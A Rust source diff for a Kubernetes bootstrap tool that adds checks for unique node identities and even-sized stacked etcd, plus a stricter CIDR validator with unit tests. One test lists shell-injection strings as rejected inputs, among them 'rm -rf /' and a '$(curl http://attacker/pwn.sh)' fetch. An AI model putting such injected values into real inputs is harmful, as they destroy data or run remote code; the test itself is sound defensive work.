@@ -420,6 +420,167 @@ fn check_distinct_node_addresses(nodes: &[(&str, &str)]) -> Result<()> {
     ))
 }
 
+/// What Kubernetes uses to tell one node from another.
+///
+/// «Unique hostname, MAC address, and product_uuid for every node» is the
+/// FIRST of the documented node prerequisites, and the one this engine never
+/// checked: «Kubernetes uses these values to uniquely identify the nodes in
+/// the cluster. If these values are not unique to each node, the installation
+/// process may fail.»
+///
+/// A node cannot answer this by itself — uniqueness is a property of the SET —
+/// which is why the node preflight prints these values and refuses nothing,
+/// and the comparison lives here, where every host is in view.
+#[derive(Debug, Clone, PartialEq, Eq, Default)]
+pub(crate) struct NodeIdentity {
+    pub hostname: String,
+    /// Only interfaces with a backing device. See [`NODE_IDENTITY_COMMAND`].
+    pub macs: Vec<String>,
+    /// Empty when the node could not be measured — NOT a duplicate. See
+    /// [`check_distinct_node_identities`].
+    pub product_uuid: String,
+}
+
+/// The one command that reads an identity, run as root on the node.
+///
+/// **`/sys/class/net/*/device` is the filter, and it is the whole reason this
+/// is not just `ip link`.** A node has interfaces whose MAC says nothing about
+/// identity: `lo` is all zeros, a bridge or a dummy is all zeros or random,
+/// and a veth pair is random per boot. Comparing those across hosts would
+/// report two nodes as duplicates because both have `lo`, and report two
+/// clones as distinct because their veths differ. An interface with a backing
+/// device — physical, or a virtio NIC in a VM, both of which have the symlink —
+/// is the one whose address is an identity.
+///
+/// `product_uuid` is mode 0400 root-only (measured 2026-12-05), so this reads
+/// as root like the rest of the bootstrap; a failure to read leaves the line
+/// empty rather than aborting, because an unmeasurable node is not a duplicate
+/// one.
+const NODE_IDENTITY_COMMAND: &str = "echo \"hostname=$(hostname 2>/dev/null)\"; \
+     for i in /sys/class/net/*; do [ -e \"$i/device\" ] && \
+     echo \"mac=$(cat \"$i/address\" 2>/dev/null)\"; done; \
+     echo \"product_uuid=$(cat /sys/class/dmi/id/product_uuid 2>/dev/null)\"; \
+     exit 0";
+
+/// Parses [`NODE_IDENTITY_COMMAND`]'s output. Pure, so the shapes that matter —
+/// a missing uuid, no physical interface at all, extra output from a login
+/// shell's banner — are a unit test and not a live experiment.
+pub(crate) fn parse_node_identity(text: &str) -> NodeIdentity {
+    let mut id = NodeIdentity::default();
+    for line in text.lines() {
+        let line = line.trim();
+        if let Some(v) = line.strip_prefix("hostname=") {
+            id.hostname = v.trim().to_string();
+        } else if let Some(v) = line.strip_prefix("mac=") {
+            let v = v.trim();
+            // All-zero addresses are what an interface without a real one
+            // reports, and two nodes both reporting them are not two nodes
+            // sharing an identity.
+            if !v.is_empty() && v.chars().any(|c| c != '0' && c != ':') {
+                id.macs.push(v.to_ascii_lowercase());
+            }
+        } else if let Some(v) = line.strip_prefix("product_uuid=") {
+            id.product_uuid = v.trim().to_string();
+        }
+    }
+    id
+}
+
+fn read_node_identity(target: &SshTarget) -> NodeIdentity {
+    // Best-effort: a host that cannot answer gives an empty identity, which
+    // `check_distinct_node_identities` treats as unmeasured rather than as a
+    // match. Every other failure of this host has already been reported by the
+    // recipes and the preflight that ran before it.
+    remote::ssh_run(target, NODE_IDENTITY_COMMAND)
+        .map(|out| parse_node_identity(&out))
+        .unwrap_or_default()
+}
+
+/// Refuses a set of nodes that Kubernetes could not tell apart.
+///
+/// Returns the warnings for what could NOT be measured — a `product_uuid` the
+/// node would not give up, a node with no interface carrying a backing device.
+/// They are warnings and not failures on purpose: «I could not measure this»
+/// and «these two are the same» are different statements, and reporting the
+/// first as the second would refuse working clusters. Saying nothing at all,
+/// though, is how a check comes to be trusted for a guarantee it never gave.
+pub(crate) fn check_distinct_node_identities(
+    nodes: &[(String, NodeIdentity)],
+) -> (Vec<String>, Result<()>) {
+    let mut unmeasured: Vec<String> = Vec::new();
+    // (what, value -> labels). One pass per dimension, so the message names
+    // WHICH of the three collided: they have different causes and different
+    // remedies.
+    let mut collisions: Vec<String> = Vec::new();
+
+    let mut note = |what: &str, pairs: Vec<(&str, String)>| {
+        let mut groups: Vec<(String, Vec<&str>)> = Vec::new();
+        for (label, value) in pairs {
+            match groups.iter_mut().find(|(v, _)| *v == value) {
+                Some((_, labels)) => labels.push(label),
+                None => groups.push((value, vec![label])),
+            }
+        }
+        for (value, labels) in groups.iter().filter(|(_, l)| l.len() > 1) {
+            collisions.push(format!("{what} {value} shared by {}", labels.join(", ")));
+        }
+    };
+
+    note(
+        "hostname",
+        nodes
+            .iter()
+            .filter(|(_, id)| !id.hostname.is_empty())
+            .map(|(label, id)| (label.as_str(), id.hostname.clone()))
+            .collect(),
+    );
+    note(
+        "product_uuid",
+        nodes
+            .iter()
+            .filter(|(_, id)| !id.product_uuid.is_empty())
+            .map(|(label, id)| (label.as_str(), id.product_uuid.clone()))
+            .collect(),
+    );
+    note(
+        "MAC",
+        nodes
+            .iter()
+            .flat_map(|(label, id)| id.macs.iter().map(move |m| (label.as_str(), m.clone())))
+            .collect(),
+    );
+
+    for (label, id) in nodes {
+        if id.hostname.is_empty() {
+            unmeasured.push(format!("{label}: hostname"));
+        }
+        if id.product_uuid.is_empty() {
+            unmeasured.push(format!("{label}: product_uuid"));
+        }
+        if id.macs.is_empty() {
+            unmeasured.push(format!("{label}: MAC of a physical interface"));
+        }
+    }
+
+    if collisions.is_empty() {
+        return (unmeasured, Ok(()));
+    }
+    (
+        unmeasured,
+        Err(Error::coded(
+            6705,
+            Error::Unavailable(super::po::tf(
+                "these nodes cannot be told apart: {groups}. Kubernetes identifies a node by its \
+                 hostname, its MAC address and its product_uuid, and two nodes sharing one write \
+                 to the SAME Node object — the cluster then reports fewer nodes than were built, \
+                 with nothing saying why. Nothing was bootstrapped. `delonix explain DX-6705` has \
+                 the cause and the fix for each of the three",
+                &[("groups", &collisions.join("; "))],
+            )),
+        )),
+    )
+}
+
 /// The node count this spec resolves to — hosts in `mode: ssh` (the bootstrap
 /// path always has them populated by now), replicas otherwise. The engine's
 /// `default` -> Cilium selection keys on it, so it is computed once here.
@@ -609,13 +770,29 @@ pub(crate) fn valid_endpoint(s: &str) -> bool {
             .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | ':'))
 }
 
-/// Simple CIDR (`10.244.0.0/16`) — only digits/`.`/`/`. Same security
-/// rationale as [`valid_endpoint`] (used in `kubeadm init`'s `--pod-network-cidr`/
-/// `--service-cidr`).
+/// A real IPv4 CIDR (`10.244.0.0/16`), parsed.
+///
+/// **It used to be a CHARACTER-SET check** — digits, `.` and `/` and nothing
+/// else — for a sound reason that it did satisfy: the value is interpolated
+/// into a remote `bash -c`, so the charset is a shell-injection defence (same
+/// rationale as [`valid_endpoint`]). The trouble was the promise. `"1"`,
+/// `"1.2.3.4"`, `"....///"` and `"10.244.0.0/99"` all passed, and the error
+/// message said «CIDR format expected» — so the real failure arrived later,
+/// from `kubeadm` on a host, after machines existed.
+///
+/// `net_profiles::Cidr4::parse` is the parser this should always have called:
+/// it keeps the charset defence (strict `u8` octets, no shorthand, no leading
+/// zeros) and adds the meaning — four octets, a prefix of 0..=32. It was
+/// written for the overlap arithmetic, and its own doc-comment already named
+/// THIS function as the weak one; wiring them together is the whole fix.
+///
+/// Host bits are accepted, not refused: `Cidr4::parse` masks them off and
+/// `kubeadm` does the same, so refusing `10.244.0.1/16` would be stricter than
+/// the tool this value is for. IPv6 stays rejected, as it already was — the
+/// charset never allowed `:` — and that is a real limit of this engine's
+/// cluster CIDRs rather than something this change introduces.
 fn valid_cidr(s: &str) -> bool {
-    !s.is_empty()
-        && s.chars()
-            .all(|c| c.is_ascii_digit() || matches!(c, '.' | '/'))
+    super::net_profiles::Cidr4::parse(s).is_some()
 }
 
 /// Kubernetes version (`1.31` or `1.31.2`) — only digits/`.`. Same
@@ -719,6 +896,36 @@ fn validate(spec: &ClusterSpec) -> Result<()> {
             )
             .into(),
         ));
+    }
+    // Stacked etcd is the DEFAULT, and with it every control plane IS an etcd
+    // member — so `controlPlane.replicas: 2` builds a two-member etcd cluster:
+    // quorum 2, fault tolerance ZERO. Losing either node freezes the API,
+    // which makes it strictly worse than the single node it was meant to
+    // improve on.
+    //
+    // The rule is not new: the `external` arm below already refuses an even
+    // `etcd.hosts` above one, for exactly this reason. It was simply never
+    // applied to the case that is the default, where the etcd members are not
+    // written down as hosts but implied by the control-plane count.
+    if spec.etcd.mode == "stacked"
+        && spec.control_plane.count() > 1
+        && spec.control_plane.count().is_multiple_of(2)
+    {
+        let n = spec.control_plane.count();
+        return Err(Error::Invalid(super::po::tf(
+            "spec.controlPlane has {n} nodes with the default stacked etcd — every control-plane IS an \
+             etcd member, so {n} members give quorum {q} and tolerate {f} failure(s): exactly as many as \
+             {m} would, so the extra machine buys no availability and raises the count that has to stay \
+             up. With 2 it is worse than 1, because quorum 2 means BOTH must be up. Kubernetes asks for \
+             an ODD number, «a minimum of three stacked control plane nodes for an HA cluster» — use 1 \
+             (dev/test, no HA), 3, 5, ...",
+            &[
+                ("n", &n.to_string()),
+                ("q", &(n / 2 + 1).to_string()),
+                ("f", &(n / 2 - 1).to_string()),
+                ("m", &(n - 1).to_string()),
+            ],
+        )));
     }
     if let Some(ep) = &spec.control_plane_endpoint {
         if !valid_endpoint(ep) {
@@ -2966,11 +3173,16 @@ fn apply_ssh(
     // passing in silence.
     let preflight_script = vmimage::workspace_dist_file("delonix-node-preflight.sh").ok();
 
-    let all_hosts: Vec<&HostSpec> = spec
+    // Paired with the role, which the node preflight needs for its port
+    // checks. Built from the two lists rather than from a predicate on the
+    // host, so «which of these is a control plane» has exactly one answer and
+    // it is the manifest's.
+    let all_hosts: Vec<(&HostSpec, &'static str)> = spec
         .control_plane
         .hosts
         .iter()
-        .chain(spec.workers.hosts.iter())
+        .map(|h| (h, ROLE_CONTROL_PLANE))
+        .chain(spec.workers.hosts.iter().map(|h| (h, ROLE_WORKER)))
         .collect();
 
     // Same `Progress` convention as `provision_and_apply` above (and
@@ -3009,10 +3221,10 @@ fn apply_ssh(
     // every host is now prepared regardless of the others' outcome and ALL
     // failures are reported together — strictly more useful for an operator
     // fixing a multi-host manifest than discovering one broken host per run.
-    let errors: Vec<String> = std::thread::scope(|scope| {
+    let (errors, identities) = std::thread::scope(|scope| {
         let handles: Vec<_> = all_hosts
             .iter()
-            .map(|h| {
+            .map(|(h, role)| {
                 let target = target_for(h, &spec.ssh);
                 let label = h.label();
                 let prep = HostPrep {
@@ -3022,20 +3234,43 @@ fn apply_ssh(
                     cli_bin: &cli_bin,
                     profile: &spec.cni,
                     preflight_script: preflight_script.as_deref(),
+                    role,
                 };
-                scope.spawn(move || prepare_host(&target, &label, &prep))
+                scope.spawn(move || {
+                    let outcome = prepare_host(&target, &label, &prep);
+                    (label, outcome)
+                })
             })
             .collect();
-        handles
-            .into_iter()
-            .filter_map(|h| match h.join() {
-                Ok(Ok(())) => None,
-                Ok(Err(e)) => Some(e.to_string()),
-                Err(_) => Some(super::po::t("host prep thread panicked").to_string()),
-            })
-            .collect()
+        let mut errors: Vec<String> = Vec::new();
+        let mut identities: Vec<(String, NodeIdentity)> = Vec::new();
+        for h in handles {
+            match h.join() {
+                Ok((label, Ok(id))) => identities.push((label, id)),
+                Ok((_, Err(e))) => errors.push(e.to_string()),
+                Err(_) => errors.push(super::po::t("host prep thread panicked").to_string()),
+            }
+        }
+        (errors, identities)
     });
     combine_host_prep_errors(errors)?;
+    // AFTER every host is prepared and BEFORE `kubeadm init`: uniqueness is a
+    // property of the set, so no single node's preflight can answer it, and
+    // refusing here means nothing was bootstrapped onto machines Kubernetes
+    // cannot tell apart.
+    let (unmeasured, distinct) = check_distinct_node_identities(&identities);
+    if !unmeasured.is_empty() {
+        // Said out loud, because the alternative is a check that is trusted
+        // for a guarantee it did not give. «I could not measure this» is not
+        // «these are distinct».
+        output::warn(&super::po::tf(
+            "node identity not fully verified: {what}. Kubernetes requires a unique hostname, MAC and \
+             product_uuid per node; what could be read was compared and did not collide, and what is \
+             listed here was not read at all",
+            &[("what", &unmeasured.join("; "))],
+        ));
+    }
+    distinct?;
     p.ok();
 
     // Dedicated etcd cluster (`etcd.mode: external`) — bootstrapped BEFORE
@@ -4698,9 +4933,24 @@ pub(crate) struct HostPrep<'a> {
     pub profile: &'a str,
     /// The preflight to push when the node's golden predates it.
     pub preflight_script: Option<&'a std::path::Path>,
+    /// `control-plane` or `worker` — which set of ports the preflight checks.
+    ///
+    /// The first thing in this struct that distinguishes the two roles:
+    /// everything above is identical on every host and was written that way on
+    /// purpose. The ports are not, because the sets differ (6443, 2379-2380,
+    /// 10257 and 10259 exist only on a control plane), and asking a worker for
+    /// a control plane's ports would refuse a node for a port nothing on it
+    /// will ever bind.
+    pub role: &'static str,
 }
 
-fn prepare_host(target: &SshTarget, label: &str, prep: &HostPrep) -> Result<()> {
+/// The two values [`HostPrep::role`] takes. Constants and not literals at the
+/// call sites: the node preflight exits 2 on any other word, so a typo here
+/// would be «uso incorrecto» on every host rather than a compile error.
+pub(crate) const ROLE_CONTROL_PLANE: &str = "control-plane";
+pub(crate) const ROLE_WORKER: &str = "worker";
+
+fn prepare_host(target: &SshTarget, label: &str, prep: &HostPrep) -> Result<NodeIdentity> {
     // Same single resolution the image build uses: a manifest with no
     // `spec.k8sVersion` used to configure a `stable:/v1.31` apt repo on hosts
     // that `resolve_vm_image` had meanwhile defaulted to the 1.36 golden.
@@ -4726,8 +4976,22 @@ fn prepare_host(target: &SshTarget, label: &str, prep: &HostPrep) -> Result<()> 
 
     install_cri(target, label, prep.cri_bin, prep.cri_service)?;
     install_cli(target, label, prep.cli_bin)?;
-    run_node_preflight(target, label, prep.profile, prep.preflight_script)?;
-    Ok(())
+    run_node_preflight(
+        target,
+        label,
+        prep.profile,
+        prep.role,
+        prep.preflight_script,
+    )?;
+    // Read here rather than parsed out of the preflight's output, and the
+    // reason is the one case that matters. `run_node_preflight` pushes the
+    // script only when the node does not HAVE it — a golden that carries an
+    // older copy keeps it — so the nodes whose identity is most likely to
+    // collide, the ones cloned from an old image, are exactly the nodes whose
+    // preflight would print no identity lines at all. The refusal cannot
+    // depend on the version of a script that lives on the machine being
+    // judged.
+    Ok(read_node_identity(target))
 }
 
 /// Where the golden image installs the node preflight, and where
@@ -4757,6 +5021,7 @@ fn run_node_preflight(
     target: &SshTarget,
     label: &str,
     profile: &str,
+    role: &str,
     script: Option<&std::path::Path>,
 ) -> Result<()> {
     if !remote::ssh_check(target, &format!("test -x {REMOTE_NODE_PREFLIGHT}")) {
@@ -4782,7 +5047,11 @@ fn run_node_preflight(
         })
         .map_err(|e| Error::Invalid(format!("[{label}] node preflight: {e}")))?;
     }
-    let out = remote::ssh_run(target, &format!("{REMOTE_NODE_PREFLIGHT} {profile}"));
+    // The role is a SECOND argument, and the script treats it as optional: a
+    // node still carrying a preflight from an older release ignores it and
+    // skips the port checks, rather than exiting 2 for «uso incorrecto» and
+    // failing every host on an argument this release added.
+    let out = remote::ssh_run(target, &format!("{REMOTE_NODE_PREFLIGHT} {profile} {role}"));
     match out {
         Ok(_) => Ok(()),
         // The script prints one line per check and exits non-zero naming what
@@ -8138,6 +8407,401 @@ workers:
         let docs = vec![cluster_doc("only")];
         let (doc, _spec) = single_cluster_doc(&docs).unwrap();
         assert_eq!(doc.metadata.name, "only");
+    }
+
+    /// `valid_cidr` is a parser now, and these are the exact strings the audit
+    /// named as passing it.
+    ///
+    /// The old one was a character-set check — digits, `.` and `/` — which is
+    /// a real shell-injection defence and was never the problem. The problem
+    /// was that it answered a different question from the one its own error
+    /// message asked («CIDR format expected»), so a manifest with
+    /// `podSubnet: "1"` was accepted here and failed later, on a host, from
+    /// kubeadm, after machines existed.
+    #[test]
+    fn valid_cidr_rejects_everything_the_audit_found_it_accepting() {
+        for bad in [
+            "1",
+            "1.2.3.4",
+            "....///",
+            "10.244.0.0/99",
+            "10.244.0.0/",
+            "/16",
+            "256.0.0.0/8",
+        ] {
+            assert!(!valid_cidr(bad), "{bad:?} is not a CIDR");
+        }
+        for good in [
+            "10.244.0.0/16",
+            "10.96.0.0/12",
+            "0.0.0.0/0",
+            "192.168.1.0/24",
+        ] {
+            assert!(valid_cidr(good), "{good:?} is a CIDR");
+        }
+        // The shell-injection defence it was written for, unchanged.
+        for evil in [
+            "10.244.0.0/16; rm -rf /",
+            "$(curl http://attacker/pwn.sh)",
+            "`whoami`",
+            "10.244.0.0/16 && reboot",
+            "",
+        ] {
+            assert!(!valid_cidr(evil), "{evil:?} must stay rejected");
+        }
+        // IPv6 stays rejected, as the charset already rejected it. A real
+        // limit of this engine's cluster CIDRs, stated rather than discovered.
+        assert!(!valid_cidr("fd00::/48"));
+    }
+
+    /// An even number of control planes above one is refused — with the
+    /// DEFAULT etcd mode, which is the whole finding.
+    ///
+    /// Stacked etcd makes every control plane an etcd member, so an even
+    /// count is an even-sized etcd cluster: it tolerates exactly as many
+    /// failures as the odd count below it, at the price of one more machine
+    /// and a larger quorum to keep alive. At 2 that tolerance is zero, and so
+    /// strictly worse than the single node the second machine was meant to
+    /// improve on. The parity rule already existed 40 lines away for
+    /// `etcd.hosts`; it had simply never been applied to the case where the
+    /// members are implied by a count instead of written down as hosts.
+    #[test]
+    fn an_even_number_of_stacked_control_planes_is_refused() {
+        let spec_with = |replicas: u32, etcd_mode: &str| ClusterSpec {
+            mode: "vm".to_string(),
+            control_plane: NodesSpec {
+                replicas: Some(replicas),
+                hosts: vec![],
+            },
+            control_plane_endpoint: Some("10.0.0.9:6443".to_string()),
+            etcd: EtcdSpec {
+                mode: etcd_mode.to_string(),
+                ..Default::default()
+            },
+            ..Default::default()
+        };
+        // (count, quorum, failures it tolerates, the odd count that tolerates
+        // the same). Written out, because the arithmetic in the message is the
+        // argument: an earlier version said «ZERO failures» for every even
+        // count, which is true of 2 and false of 4.
+        for (even, quorum, tolerates, same_as) in [(2u32, 2, 0, 1), (4, 3, 1, 3)] {
+            let err = validate(&spec_with(even, "stacked")).expect_err("must refuse");
+            let text = err.to_string();
+            for expected in [
+                "stacked etcd".to_string(),
+                format!("quorum {quorum}"),
+                format!("tolerate {tolerates} failure(s)"),
+                format!("as many as {same_as} would"),
+            ] {
+                assert!(
+                    text.contains(&expected),
+                    "the refusal for {even} must say {expected:?}: {text}"
+                );
+            }
+        }
+        for odd in [1u32, 3, 5] {
+            // Odd is fine, and 1 stays fine: dev/test with no HA is a
+            // supported shape, not a mistake.
+            assert!(
+                validate(&spec_with(odd, "stacked")).is_ok(),
+                "{odd} control planes must be accepted"
+            );
+        }
+    }
+
+    /// The rule is keyed on STACKED etcd, and this is what makes that
+    /// load-bearing: with an external etcd cluster the control planes hold no
+    /// quorum of their own, so two of them are a perfectly good HA pair and
+    /// refusing them would be inventing a rule Kubernetes does not have.
+    /// The B7 refusal, driven from the YAML a user actually writes.
+    ///
+    /// `validate` is reached from the CLI only through `cluster apply` and
+    /// `cluster upgrade`, both of which go on to touch machines; so the
+    /// end-to-end measurement is made here instead, over the REAL loader —
+    /// `manifest::load_str` + `single_cluster_doc` + `validate` — which is
+    /// every step `apply_one` takes before it dispatches on the mode. A
+    /// struct-literal fixture cannot show that `etcd:` with no `mode:` key
+    /// defaults to `stacked`, and that default is half of this finding: the
+    /// manifest that trips the rule is the one that says nothing about etcd.
+    #[test]
+    fn the_even_control_plane_refusal_from_the_manifest_a_user_writes() {
+        // Flush-left raw strings, because YAML is indentation and a `\`
+        // line continuation eats the indentation of the line after it — which
+        // is how the first draft of this fixture produced a manifest that
+        // would not parse.
+        let manifest = |name: &str, cps: &[&str], etcd: &str| {
+            let hosts: String = cps
+                .iter()
+                .map(|a| format!("      - address: {a}\n"))
+                .collect();
+            format!(
+                r#"apiVersion: cluster.delonix.io/v1beta1
+kind: KubernetesCluster
+metadata:
+  name: {name}
+spec:
+  mode: ssh
+  k8sVersion: "1.34"
+  podSubnet: 10.244.0.0/16
+  serviceSubnet: 10.96.0.0/12
+  cni: none
+  controlPlaneEndpoint: "k8s-api.example.com:6443"
+  controlPlane:
+    hosts:
+{hosts}  workers:
+    hosts:
+      - address: 10.0.0.21
+  ssh:
+    user: delonix
+    keyPath: ~/.ssh/id_ed25519
+{etcd}"#
+            )
+        };
+        let verdict = |text: &str| -> std::result::Result<(), String> {
+            let docs = manifest::load_str(text, "b7.yaml").expect("the manifest parses");
+            let (_, spec) = single_cluster_doc(&docs).expect("one cluster document");
+            validate(&spec).map_err(|e| e.to_string())
+        };
+
+        let stacked = "  etcd:\n    mode: stacked\n";
+        let silent = ""; // no `etcd:` at all — the default, and the real case
+        let external = r#"  etcd:
+    mode: external
+    hosts:
+      - address: 10.0.0.31
+      - address: 10.0.0.32
+      - address: 10.0.0.33
+"#;
+
+        // 1 — accepted: dev/test, no HA claimed.
+        assert!(verdict(&manifest("um", &["10.0.0.11"], silent)).is_ok());
+        // 2 — REFUSED, both when etcd is named and when it is left out.
+        for (what, etcd) in [("named", stacked), ("defaulted", silent)] {
+            let err = verdict(&manifest("par", &["10.0.0.11", "10.0.0.12"], etcd)).unwrap_err();
+            assert!(
+                err.contains("quorum 2") && err.contains("tolerate 0 failure"),
+                "2 control planes with {what} stacked etcd must be refused, got: {err}"
+            );
+        }
+        // 3 — accepted.
+        assert!(verdict(&manifest(
+            "tres",
+            &["10.0.0.11", "10.0.0.12", "10.0.0.13"],
+            silent
+        ))
+        .is_ok());
+        // 4 — REFUSED, and the message names the quorum THIS count gives, not
+        // a constant: 4 members, quorum 3.
+        let err = verdict(&manifest(
+            "quatro",
+            &["10.0.0.11", "10.0.0.12", "10.0.0.13", "10.0.0.14"],
+            silent,
+        ))
+        .unwrap_err();
+        // And the tolerance is the one THIS count really has. The first
+        // version of this message said «tolerate ZERO failures» for every even
+        // count, which is true of 2 and false of 4: four members with quorum 3
+        // tolerate ONE. Found by rendering the message and reading it, not by
+        // any test — so the test now pins the arithmetic for a count where the
+        // wrong answer and the right one differ.
+        assert!(
+            err.contains("4 nodes")
+                && err.contains("quorum 3")
+                && err.contains("tolerate 1 failure(s)")
+                && err.contains("as many as 3 would"),
+            "{err}"
+        );
+        // 2 with a 3-member external etcd — accepted: the control planes are
+        // not the etcd members, so the parity that matters is the hosts', and
+        // that rule already existed.
+        assert!(verdict(&manifest(
+            "par-externo",
+            &["10.0.0.11", "10.0.0.12"],
+            external
+        ))
+        .is_ok());
+    }
+
+    #[test]
+    fn two_control_planes_are_fine_when_etcd_is_external() {
+        let spec = ClusterSpec {
+            mode: "ssh".to_string(),
+            control_plane: NodesSpec {
+                replicas: None,
+                hosts: vec![host("cp1"), host("cp2")],
+            },
+            control_plane_endpoint: Some("10.0.0.9:6443".to_string()),
+            etcd: EtcdSpec {
+                mode: "external".to_string(),
+                hosts: vec![host("e1"), host("e2"), host("e3")],
+            },
+            ..Default::default()
+        };
+        assert!(
+            validate(&spec).is_ok(),
+            "{:?}",
+            validate(&spec).err().map(|e| e.to_string())
+        );
+    }
+
+    fn ident(hostname: &str, macs: &[&str], uuid: &str) -> NodeIdentity {
+        NodeIdentity {
+            hostname: hostname.to_string(),
+            macs: macs.iter().map(|m| m.to_string()).collect(),
+            product_uuid: uuid.to_string(),
+        }
+    }
+
+    /// The node's own report, parsed.
+    #[test]
+    fn a_nodes_identity_is_read_out_of_its_own_report() {
+        let id = parse_node_identity(
+            "Welcome to Ubuntu 24.04 LTS\n\
+             hostname=cp1\n\
+             mac=52:54:00:AB:CD:01\n\
+             mac=00:00:00:00:00:00\n\
+             mac=\n\
+             product_uuid=9e8b2388-6f50-4509-aa53-4c848d479677\n",
+        );
+        assert_eq!(id.hostname, "cp1");
+        // Lower-cased, so two nodes reporting the same address in different
+        // case are the duplicate they are.
+        assert_eq!(id.macs, vec!["52:54:00:ab:cd:01".to_string()]);
+        assert_eq!(id.product_uuid, "9e8b2388-6f50-4509-aa53-4c848d479677");
+        // An all-zero address is what an interface without a real one reports,
+        // and two nodes both reporting it are not two nodes sharing an
+        // identity — dropping it here is what stops every pair of nodes from
+        // looking like a collision.
+        let zeros = parse_node_identity("hostname=w1\nmac=00:00:00:00:00:00\nproduct_uuid=\n");
+        assert!(zeros.macs.is_empty(), "{:?}", zeros.macs);
+        assert!(zeros.product_uuid.is_empty());
+    }
+
+    /// Each of the three dimensions refuses on its own, and the message says
+    /// WHICH — they have different causes and different fixes.
+    #[test]
+    fn each_shared_identity_is_refused_and_named() {
+        for (what, nodes) in [
+            (
+                "hostname",
+                vec![
+                    (
+                        "cp1".to_string(),
+                        ident("node", &["aa:00:00:00:00:01"], "u1"),
+                    ),
+                    (
+                        "cp2".to_string(),
+                        ident("node", &["aa:00:00:00:00:02"], "u2"),
+                    ),
+                ],
+            ),
+            (
+                "product_uuid",
+                vec![
+                    (
+                        "cp1".to_string(),
+                        ident("a", &["aa:00:00:00:00:01"], "same"),
+                    ),
+                    (
+                        "cp2".to_string(),
+                        ident("b", &["aa:00:00:00:00:02"], "same"),
+                    ),
+                ],
+            ),
+            (
+                "MAC",
+                vec![
+                    ("cp1".to_string(), ident("a", &["aa:00:00:00:00:09"], "u1")),
+                    ("cp2".to_string(), ident("b", &["aa:00:00:00:00:09"], "u2")),
+                ],
+            ),
+        ] {
+            let (_, verdict) = check_distinct_node_identities(&nodes);
+            let text = verdict
+                .expect_err("a shared identity must be refused")
+                .to_string();
+            assert!(
+                text.contains(what),
+                "the refusal must name the dimension that collided ({what}): {text}"
+            );
+            assert!(
+                text.contains("cp1") && text.contains("cp2"),
+                "and the nodes: {text}"
+            );
+        }
+    }
+
+    /// A set the engine CAN tell apart is accepted — the three distinct
+    /// libvirt UUIDs of a real 3+1 delonix cluster, measured on 2026-12-05.
+    #[test]
+    fn distinct_nodes_are_accepted_and_nothing_is_reported_unmeasured() {
+        let nodes = vec![
+            (
+                "cp1".to_string(),
+                ident(
+                    "cp1",
+                    &["52:54:00:00:00:01"],
+                    "9e8b2388-6f50-4509-aa53-4c848d479677",
+                ),
+            ),
+            (
+                "cp2".to_string(),
+                ident(
+                    "cp2",
+                    &["52:54:00:00:00:02"],
+                    "9d5b6044-c1e9-4b74-8c86-9b4887bcd070",
+                ),
+            ),
+            (
+                "w1".to_string(),
+                ident(
+                    "w1",
+                    &["52:54:00:00:00:03"],
+                    "f220df8d-47ab-445e-8ef3-f084c1c2c6f5",
+                ),
+            ),
+        ];
+        let (unmeasured, verdict) = check_distinct_node_identities(&nodes);
+        assert!(
+            verdict.is_ok(),
+            "{:?}",
+            verdict.err().map(|e| e.to_string())
+        );
+        assert!(unmeasured.is_empty(), "{unmeasured:?}");
+    }
+
+    /// «I could not measure this» is NOT «these two are the same».
+    ///
+    /// `product_uuid` is mode 0400 root-only, and a node that will not give it
+    /// up reports nothing. Two such nodes both report nothing — and reading
+    /// that as a shared value would refuse working clusters for a file
+    /// permission. It is reported as unverified instead, by name, because a
+    /// check that stays quiet about what it did not measure is trusted for a
+    /// guarantee it never gave.
+    #[test]
+    fn an_unmeasurable_identity_is_reported_not_treated_as_a_duplicate() {
+        let nodes = vec![
+            ("cp1".to_string(), ident("cp1", &["52:54:00:00:00:01"], "")),
+            ("w1".to_string(), ident("w1", &["52:54:00:00:00:02"], "")),
+        ];
+        let (unmeasured, verdict) = check_distinct_node_identities(&nodes);
+        assert!(
+            verdict.is_ok(),
+            "two unreadable uuids are not a duplicate: {:?}",
+            verdict.err().map(|e| e.to_string())
+        );
+        assert_eq!(
+            unmeasured,
+            vec![
+                "cp1: product_uuid".to_string(),
+                "w1: product_uuid".to_string()
+            ],
+            "and both must be named as unverified"
+        );
+        // A node with no physical interface at all is the same kind of gap.
+        let (gaps, ok) = check_distinct_node_identities(&[("x".to_string(), ident("x", &[], "u"))]);
+        assert!(ok.is_ok());
+        assert_eq!(gaps, vec!["x: MAC of a physical interface".to_string()]);
     }
 
     // --- #799: the pod network of a multi-node kubeadm cluster ---------------
